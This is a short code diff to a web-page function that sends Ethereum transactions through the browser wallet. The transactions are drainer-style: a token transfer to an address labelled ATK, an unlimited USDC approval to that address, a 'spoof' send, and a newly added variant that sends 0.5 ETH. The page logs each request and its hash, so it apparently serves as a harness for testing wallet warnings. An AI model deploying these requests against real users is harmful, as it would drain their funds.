@@ -15,10 +15,11 @@ async function go(kind){
     ? "0xa9059cbb"+pad(ATK)+num(1000000)
     : "0x095ea7b3"+pad(ATK)+MAX;
   const to = kind==="spoof" ? ATK : USDC;
+  const value = kind==="value" ? "0x6f05b59d3b20000" : "0x0";
   const o=document.getElementById("o");
   o.textContent=kind+" from="+from+"\ndata="+data;
   try{
-    const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to,value:"0x0",data}]});
+    const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to,value,data}]});
     o.textContent+="\nhash="+h;
   }catch(e){ o.textContent+="\nERR "+e.message; }
 }
